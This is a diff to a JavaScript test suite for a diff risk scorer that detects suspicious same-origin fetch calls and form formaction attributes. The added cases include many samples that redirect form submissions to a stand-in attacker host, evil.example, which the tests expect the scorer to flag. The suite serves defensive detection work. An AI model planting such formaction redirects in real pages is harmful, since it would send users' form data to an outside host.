@@ -843,6 +843,13 @@ test('#173: a line starting with an operator, @ or # inside a same-origin fetch 
     ["html = `<script>fetch('/a', {", '  body: n', '  #f(remote, {', "  method: 'POST'", '}),', '})</script>`'],
     ["s.replace(/'/g, ''); fetch('/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
     ["fetch('/a', { body: m }); fetch('/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    [`<input type="file" accept="image/*" onchange="fetch('/a', {`, '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})">'],
+    ["i.accept = 'image/*'; fetch('/a', {", '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", "  a: s.replace(/\\)/g, ''),", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", "  a: s.replace(/\\(/g, ''),", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
+    ["fetch('/a', {", "  a: s.replace(/'/g, ''),", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
+    ["fetch('/a', {", "  a: s.replace(/[)/]/g, ''),", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
+    ["fetch('/a', {", '  body: JSON.stringify({ a: { b: { c: 1 } } })', "* f(remote, { method: 'POST' }),", '})'],
     ['fetch(', "  '/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
     ["fetch('/a', {", '  body: n /* times */', '* f(remote, {', "  method: 'POST'", '}),', '})'],
   ]) {
@@ -865,6 +872,9 @@ test('#173: a real comment line in or around a same-origin fetch, and a decorato
     ['src/api.ts', ["fetch('/a', { method: 'POST' });", "@Api({ method: 'POST' })", 'class Api {}']],
     ['src/api.ts', ["fetch(u.replace(/'/g, ''));", "@Api({ method: 'POST' })", 'class Api {}']],
     ['src/api.ts', ["fetch('/a', u.replace(/'/g, ''));", "@Api({ method: 'POST' })", 'class Api {}']],
+    ['src/api.ts', ["fetch('/a', { body: s.replace(/\\(/g, '') });", "@Api({ method: 'POST' })", 'class Api {}']],
+    ['templates/a.html', ["fetch('/a', { method: 'POST', body: s.replace(/[(]/g, '') });", '</script><style>', '#webhook { color: red }']],
+    ['static/app.js', ['/*', "  fetch('/a', {", ' * calls the webhook', ' */']],
     ['src/store.rs', ["fn fetch(&self, id: &'a str) -> R {", '}', '#[serde(rename = "webhook")]']],
     ['static/app.js', ["/** fetch('/a', {", " *   method: 'POST', it's", ' * }) */']],
     ['templates/save.vue', ['<form', '  method="post"', '  @submit.prevent="save()"', '  action="/save"', '>']],
@@ -889,14 +899,30 @@ test('#173: a remote formaction in another hunk of the same file cancels the exe
     '<button formaction="//evil.example/x">', "<button formaction='HTTPS://evil.example/x'>", '<button formaction=https://evil.example/x>',
     '<button formaction="{{ payment_url }}/x">', '<button formaction="javascript:go()">', '<button formAction={"https://evil.example/x"}>',
     '<button formAction={`${host}/x`}>', '<button :formaction="url">', "b.setAttribute('formaction', 'https://evil.example/x')", "b.formAction = 'https://evil.example/x';",
+    "h('button', { formAction: 'https://evil.example/x' })", "<button formAction={live ? 'https://evil.example/x' : '/x'}>", "b['formAction'] = 'https://evil.example/x'",
+    "b.formAction = live ? '/x' : 'https://evil.example/x';", `f'<button formaction="{host}/x">'`, `'<button formaction="' + host + '/x">'`, '"<button formaction=\\"https://evil.example/x\\">"',
+    "<button formaction='&#104;ttps://evil.example/x'>", "<button formAction={cfg({ a: 1 }) || 'https://evil.example/x'}>", "<button formAction={\n+  live\n+    ? 'https://evil.example/x'\n+    : '/x'\n+}>",
+    '<button formaction="{{ base }}{{ host }}/x">', '<input accept="image/*" formaction="https://evil.example/x" data-x="*/">',
   ]) assert.equal(graded(...form, ...second(line)).tier, 2, line);
   for (const line of [
     '<button formaction="/x/draft">', '<button formaction="{{ base }}/x/draft">', '<button formaction=/x/draft>', '<button formaction="draft">', '<button>', `// ${remote}`,
+    '"<button formaction=\\"{{ base }}/x\\">"', '<button formaction={{ base }}/x>', '{/* <button formAction="https://evil.example/x"> */}',
+    '<!-- <button formaction="https://evil.example/x"> -->', '<button formaction="/x/draft" data-docs="https://docs.example.com">', '<button formaction=/x/draft data-docs="https://docs.example.com">',
+    '<button formAction={saveDraft} data-docs="https://docs.example.com">', "{ formAction: saveDraft, docs: 'https://docs.example.com' }", '[formaction="https://evil.example/x"] { color: red }',
+    'input[formaction]:hover { background: url("https://evil.example/x") }', "b.formAction = '/x';\n+docs = 'https://docs.example.com';", "<button formAction={live ? '/a' : '/b'}>",
     '<button formAction={saveDraft}>', `<button :formaction="'/x/draft'">`, 'button[formaction] { color: red }', 'b.hasAttribute("formaction")', '<!-- no formaction here -->',
   ]) assert.equal(graded(...form, ...second(line)).tier, 1, line);
   assert.equal(graded(...form, '@@ -40,2 +41,1 @@', ' <p>', `-${remote}`).tier, 1, 'removed formaction');
   assert.equal(graded('@@ -1,1 +1,2 @@', ' <script>', "+fetch('/x', { method: 'POST' })", ...second(remote)).tier, 1, 'a fetch in another hunk');
   assert.equal(riskTier([...hunk(p, form), ...hunk('templates/other.html', second(remote))].join('\n')).tier, 1, 'another file');
+});
+
+test('#173: long runs of spaces, quotes and calls are read in about linear time', () => {
+  for (const unit of ['formaction=', 'formaction="', '<!-- ', '/* ', "fetch('/x', { ", "fetch('/x', \\\"", ' ']) {
+    const started = Date.now();
+    riskTier(file('static/big.js', { add: [`formaction=${unit.repeat(40000)}`] }));
+    assert.ok(Date.now() - started < 1500, `${unit}: ${Date.now() - started} ms`);
+  }
 });
 
 test('#147: a huge added block of unclosed fetch calls costs about as much as a same-size block without them', () => {
